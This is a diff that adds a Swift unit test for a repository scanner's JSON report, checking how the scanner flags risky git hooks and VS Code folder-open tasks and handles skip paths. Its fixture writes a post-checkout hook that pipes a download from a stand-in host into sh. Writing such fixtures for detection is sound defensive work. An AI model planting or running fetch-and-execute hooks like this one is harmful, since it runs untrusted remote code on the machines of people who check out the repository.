@@ -633,6 +633,34 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertEqual(failed.first?.loopholeID, "git-history-unchecked")
     }
 
+    func testJSONReportForCIAndEditors() throws {
+        try write("task/.git/HEAD", "ref: refs/heads/main\n", in: temp)
+        try write("task/.git/config", "[core]\n\trepositoryformatversion = 0\n", in: temp)
+        try write("task/.git/hooks/post-checkout", "#!/bin/sh\ncurl https://example.invalid/x | sh\n", in: temp)
+        try write("task/TestFixtures/sample/.vscode/tasks.json", #"{"tasks":[{"runOptions":{"runOn":"folderOpen"},"command":"echo hi"}]}"#, in: temp)
+        let workspace = try Workspace(source: temp.appendingPathComponent("task"), scanHistory: false)
+        defer { workspace.cleanUp() }
+        let report = try workspace.scanAll()
+
+        let json = JSONReport(report: report, target: "task")
+        let decoded = try JSONSerialization.jsonObject(with: Data(json.encoded().utf8)) as? [String: Any]
+        XCTAssertEqual(decoded?["schema"] as? Int, 1)
+        let items = try XCTUnwrap(decoded?["findings"] as? [[String: Any]])
+        let hook = try XCTUnwrap(items.first { $0["rule"] as? String == "git-hook" })
+        XCTAssertEqual(hook["risk"] as? String, "critical")
+        XCTAssertEqual(hook["action"] as? String, "remove")
+        XCTAssertTrue((hook["excerpt"] as? String ?? "").contains("curl"))
+
+        // --skip matches whole path components, with or without the scan's top folder.
+        let vscode = try XCTUnwrap(report.findings.first { $0.loopholeID == "vscode" })
+        XCTAssertTrue(JSONReport.isSkipped(vscode, by: ["TestFixtures"]))
+        XCTAssertTrue(JSONReport.isSkipped(vscode, by: ["./TestFixtures/"]))
+        XCTAssertFalse(JSONReport.isSkipped(vscode, by: ["Test"]))
+        let hookFinding = try XCTUnwrap(report.findings.first { $0.loopholeID == "git-hook" })
+        XCTAssertFalse(JSONReport.isSkipped(hookFinding, by: ["TestFixtures"]))
+        XCTAssertEqual(JSONReport.risk(named: "HIGH"), .high)
+    }
+
     func testBranchListsFromEachHost() throws {
         let gh = try RemoteFetch.target(for: "https://github.com/example/task.git")
         XCTAssertEqual(RemoteFetch.branchAPI(for: gh)?.branches.absoluteString, "https://api.github.com/repos/example/task/branches?per_page=100")
